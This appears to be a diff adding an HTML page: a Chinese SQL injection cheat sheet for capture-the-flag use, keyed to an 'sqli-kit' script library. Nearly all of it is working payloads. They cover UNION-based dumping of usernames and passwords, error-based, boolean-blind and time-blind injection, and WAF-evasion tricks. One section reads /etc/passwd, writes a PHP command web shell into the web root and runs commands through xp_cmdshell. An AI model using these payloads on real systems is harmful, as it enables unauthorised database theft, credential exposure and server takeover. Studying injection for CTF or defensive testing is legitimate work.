@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>SQL 注入速查卡</title>
+<style>
+:root{--bg:#0b0d12;--card:#141821;--line:#232936;--fg:#e6e9f0;--dim:#8b93a7;--acc:#8b5cf6;
+--ok:#3ddc97;--warn:#f5b942;--bad:#ff6b6b}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);
+font:14px/1.65 -apple-system,"Segoe UI","Microsoft YaHei",sans-serif}
+.wrap{max-width:1240px;margin:0 auto;padding:36px 22px 90px}
+h1{font-size:24px;margin:0 0 4px}
+.sub{color:var(--dim);font-size:13px;margin-bottom:26px}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(360px,1fr));gap:16px}
+section{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:16px 18px}
+h2{font-size:15px;margin:0 0 10px;padding-left:9px;border-left:3px solid var(--acc)}
+h3{font-size:12px;color:var(--dim);margin:14px 0 6px;font-weight:600;
+text-transform:uppercase;letter-spacing:.6px}
+code,pre{font-family:"Cascadia Code",Consolas,monospace}
+pre{background:#0a0c11;border:1px solid var(--line);border-radius:8px;padding:10px 12px;
+overflow-x:auto;margin:6px 0;font-size:12.5px;line-height:1.6}
+code{background:#1b2130;padding:1px 6px;border-radius:4px;font-size:12.5px}
+table{border-collapse:collapse;width:100%;font-size:12.5px}
+th,td{text-align:left;padding:5px 8px;border-bottom:1px solid var(--line);vertical-align:top}
+th{color:var(--dim);font-weight:600}
+.note{color:var(--dim);font-size:12.5px;margin:6px 0 0}
+.ok{color:var(--ok)}.warn{color:var(--warn)}.bad{color:var(--bad)}
+.pill{display:inline-block;background:#1b2130;border:1px solid var(--line);border-radius:999px;
+padding:2px 10px;font-size:11.5px;color:var(--dim);margin:2px 4px 2px 0}
+.flow{display:flex;flex-wrap:wrap;gap:8px;align-items:center;font-size:12.5px;color:var(--dim)}
+.flow b{color:var(--acc)}
+@media print{body{background:#fff;color:#000}section{page-break-inside:avoid}}
+</style>
+</head>
+<body>
+<div class="wrap">
+<h1>SQL 注入速查卡</h1>
+<div class="sub">配合 sqli-kit 脚本库使用　·　打印机友好（Ctrl+P 一页A4起）</div>
+
+<div class="flow" style="margin-bottom:22px">
+<b>1 判类型</b>→<b>2 找注入点</b>→<b>3 定列数</b>→<b>4 找回显</b>→<b>5 列表</b>→<b>6 取数据</b>→<b>7 找 flag</b>
+　<span>卡在哪一步就跳到对应脚本，别乱试</span>
+</div>
+
+<div class="grid">
+
+<section>
+<h2>0. 先分清：你的目标到底是不是 SQL</h2>
+<table>
+<tr><th>现象</th><th>大概率</th></tr>
+<tr><td>加单引号报 SQL 语法错</td><td>SQL 注入（继续往下）</td></tr>
+<tr><td>JSON 返回 login:true 且字段能塞对象</td><td>NoSQL（去 09_nosqli）</td></tr>
+<tr><td>加什么都不变，页面纯静态</td><td>反射型/无注入，换参数或换位置</td></tr>
+<tr><td>返回 403 且带 WAF 特征头</td><td>先过 WAF（去 06_bypass）</td></tr>
+</table>
+<h3>判断数据库</h3>
+<pre>MySQL  : SELECT @@version / version()
+SQLite : SELECT sqlite_version()
+MSSQL  : SELECT @@version
+PG     : SELECT version()</pre>
+<p class="note">更快的办法：随便塞个 <code>'</code> 看报错原文，报错里就写着库名和版本。</p>
+</section>
+
+<section>
+<h2>1. 定列数（ORDER BY）</h2>
+<pre>1' ORDER BY 1-- -
+1' ORDER BY 2-- -
+...
+直到报错，报错的序号 -1 就是列数</pre>
+<h3>不想二分？直接试 UNION</h3>
+<pre>1' UNION SELECT 1-- -
+1' UNION SELECT 1,2-- -
+1' UNION SELECT 1,2,3-- -</pre>
+<p class="note">数字型去掉引号：<code>1 ORDER BY 3-- -</code>。注释符 MySQL 用 <code>-- -</code>（后面必须有空格），也可以 <code>#</code>。</p>
+</section>
+
+<section>
+<h2>2. 找回显列</h2>
+<pre>1' UNION SELECT 'm1','m2','m3'-- -</pre>
+<p class="note">哪个标记出现在页面上，那一列就回显。都看不到说明页面不回显 → 转报错注入或盲注。</p>
+<h3>只回显一列也能取一切</h3>
+<pre>1' UNION SELECT concat(0x7e,(SELECT version()),0x7e),2,3-- -</pre>
+</section>
+
+<section>
+<h2>3. 库 / 表 / 字段</h2>
+<h3>MySQL</h3>
+<pre>database()
+(SELECT group_concat(table_name) FROM information_schema.tables
+ WHERE table_schema=database())
+(SELECT group_concat(column_name) FROM information_schema.columns
+ WHERE table_name='users')</pre>
+<h3>SQLite</h3>
+<pre>(SELECT group_concat(name) FROM sqlite_master WHERE type='table')
+(SELECT group_concat(sql) FROM sqlite_master WHERE name='users')</pre>
+<h3>PostgreSQL</h3>
+<pre>current_database()
+(SELECT string_agg(tablename,',') FROM pg_tables WHERE schemaname='public')</pre>
+</section>
+
+<section>
+<h2>4. 取数据</h2>
+<pre>-- 单值
+1' UNION SELECT (SELECT password FROM users LIMIT 1),2,3-- -
+
+-- 多行拼一起（最常用）
+1' UNION SELECT group_concat(username,0x3a,password),2,3 FROM users-- -
+
+-- 避开逗号被过滤
+1' UNION SELECT group_concat(username||':'||password),2,3 FROM users-- -
+
+-- 长度被截断？分段取
+group_concat(substr(payload,1,64))</pre>
+<p class="note"><code>group_concat</code> 默认上限 1024 字符（MySQL），超了会被砍。<code>SET SESSION group_concat_max_len=99999</code> 或分段。</p>
+</section>
+
+<section>
+<h2>5. 报错注入（不回显时首选）</h2>
+<h3>MySQL extractvalue</h3>
+<pre>1' AND extractvalue(1,concat(0x7e,(SELECT version())))-- -</pre>
+<p class="note">报错里形如 <code>XPATH syntax error: '~5.7.44'</code>。一次最多约 32 字符，要分段：</p>
+<pre>extractvalue(1,concat(0x7e,(SELECT substr((SELECT flag FROM users LIMIT 1),1,30))))</pre>
+<h3>MySQL updatexml</h3>
+<pre>1' AND updatexml(1,concat(0x7e,(SELECT database())),1)-- -</pre>
+<h3>MSSQL</h3>
+<pre>1' AND 1=convert(int,(SELECT @@version))-- -</pre>
+<h3>PostgreSQL</h3>
+<pre>1' AND 1=cast((SELECT version()) as int)-- -</pre>
+</section>
+
+<section>
+<h2>6. 布尔盲注</h2>
+<pre>-- 先确认真假能区分
+1' AND 1=1-- -      ← 真，页面正常
+1' AND 1=2-- -      ← 假，页面变化
+
+-- 取长度
+1' AND length((SELECT database()))>5-- -
+
+-- 逐字符（二分比线性快 10 倍）
+1' AND ascii(substr((SELECT database()),1,1))>100-- -
+1' AND substr((SELECT database()),1,1)='a'-- -</pre>
+<p class="note"><code>substr</code> 字符串比较能躲开 <code>ascii()</code> 被禁的情况；MySQL 也可用 <code>mid()</code> / <code>ORD()</code>。</p>
+</section>
+
+<section>
+<h2>7. 时间盲注（页面无差异时）</h2>
+<pre>MySQL    1' AND sleep(3)-- -
+          1' AND IF(1=1,sleep(3),0)-- -
+          1' AND BENCHMARK(5000000,md5(1))-- -
+MSSQL    1'; WAITFOR DELAY '0:0:3'-- -
+PG       1' AND pg_sleep(3)-- -
+SQLite   1' AND 1=randomblob(100000000)-- -</pre>
+<p class="note">先测抖动：<code>05_time/time_calibrate.py</code> 会告诉你 sleep 1 秒的实际偏移，阈值别拍脑袋定。</p>
+</section>
+
+<section>
+<h2>8. 绕过（被 WAF 拦了才看）</h2>
+<table>
+<tr><th>被拦的</th><th>换法</th></tr>
+<tr><td>空格</td><td><code>/**/</code>　<code>%09</code>　<code>%0a</code>　<code>+</code>　<code>()</code></td></tr>
+<tr><td>union select</td><td><code>UnIoN/**/SeLeCt</code>　<code>/*!50000union*/</code></td></tr>
+<tr><td>and / or</td><td><code>&amp;&amp;</code>　<code>||</code>　<code>%26%26</code></td></tr>
+<tr><td>substr</td><td><code>mid()</code>　<code>left()</code>　<code>substring()</code></td></tr>
+<tr><td>ascii</td><td><code>ord()</code>　<code>hex()</code>　直接字符串比较</td></tr>
+<tr><td>等号</td><td><code>like</code>　<code>regexp</code>　<code>in</code>　<code>between</code>　<code>&lt;=&gt;</code></td></tr>
+<tr><td>information_schema</td><td><code>mysql.innodb_table_stats</code>　<code>sys.schema_table_statistics</code></td></tr>
+<tr><td>逗号</td><td><code>join</code> 代替　<code>substr(x from 1 for 1)</code></td></tr>
+</table>
+<p class="note">顺序别反：先确认「请求能不能到」，再折腾「到了会不会被拦」。</p>
+</section>
+
+<section>
+<h2>9. 读写文件 / 命令（有权限才有戏）</h2>
+<pre>-- 读
+1' UNION SELECT load_file('/etc/passwd'),2,3-- -
+
+-- 写 shell（需要 secure_file_priv 放开 + 目录可写）
+1' UNION SELECT '&lt;?php @system($_GET[0]);?&gt;',2,3
+   INTO OUTFILE '/var/www/html/s.php'-- -
+
+-- MSSQL 直接执行命令
+1'; EXEC xp_cmdshell 'whoami'-- -</pre>
+<p class="note"><code>secure_file_priv</code> 为空才允许任意路径；<code>INTO OUTFILE</code> 不能覆盖已有文件。</p>
+</section>
+
+<section>
+<h2>10. 卡住了怎么办：对照排查</h2>
+<table>
+<tr><th>症状</th><th>先查什么</th></tr>
+<tr><td>加引号没反应</td><td>是不是数字型 / 双引号型 / 括号包裹：试 <code>1)</code> <code>1")</code></td></tr>
+<tr><td>UNION 报列数不对</td><td>ORDER BY 二分重来，注意 NULL 占位</td></tr>
+<tr><td>UNION 成功但页面没变</td><td>列对但都不回显 → 换报错注入</td></tr>
+<tr><td>报错注入没回显</td><td>错误被吞了 → 看状态码/长度差异，转布尔盲注</td></tr>
+<tr><td>盲注结论乱跳</td><td>页面有随机内容（时间戳/广告）→ 比对要取"骨架"不要整页</td></tr>
+<tr><td>时间盲注偶尔超时</td><td>抖动大于 sleep → 加大 sleep 或每条件打两次</td></tr>
+<tr><td>全是 403</td><td>WAF，去 06_bypass；先跑 01_probe/waf_fingerprint.py</td></tr>
+</table>
+</section>
+
+<section>
+<h2>11. 拿到数据之后</h2>
+<pre>-- 密码散列先认清类型
+python 07_dump/hash_hint.py --hash 5f4dcc3b5aa765d61d8327deb882cf99
+
+-- 结构不清就整体导出
+python 07_dump/schema_dump.py --url "..." --cols 3 --quote ""
+python 07_dump/data_export.py --url "..." --cols 3 --quote "" \
+       --table users --columns id,username,flag --out users.csv</pre>
+<p class="note">导出前先想清楚要哪几列，<code>SELECT *</code> 在盲注里是灾难。</p>
+</section>
+
+<section>
+<h2>12. 脚本速查（按阶段）</h2>
+<table>
+<tr><th>阶段</th><th>脚本</th></tr>
+<tr><td>找注入点</td><td>01_probe/param_scan.py　header_scan.py　waf_fingerprint.py</td></tr>
+<tr><td>UNION</td><td>02_union/orderby_probe.py　union_probe.py　union_extract.py</td></tr>
+<tr><td>报错</td><td>03_error/err_payload.py　err_extract.py</td></tr>
+<tr><td>布尔</td><td>04_bool/bool_compare.py　bool_engine.py</td></tr>
+<tr><td>时间</td><td>05_time/time_calibrate.py　time_engine.py</td></tr>
+<tr><td>绕过</td><td>06_bypass/keyword_mutate.py　encode_layers.py　space_comment.py</td></tr>
+<tr><td>取数据</td><td>07_dump/schema_dump.py　data_export.py　hash_hint.py</td></tr>
+<tr><td>发包</td><td>08_transport/req_send.py　raw_replay.py　json_probe.py</td></tr>
+<tr><td>NoSQL</td><td>09_nosqli/nosql_probe.py</td></tr>
+<tr><td>防守</td><td>10_defense/code_audit.py　log_detect.py　payload_lint.py</td></tr>
+<tr><td>一把梭</td><td>11_ctf/flag_hunt.py　blind_speed.py</td></tr>
+<tr><td>出报告</td><td>12_report/report_html.py</td></tr>
+</table>
+</section>
+
+</div>
+</div>
+</body>
+</html>
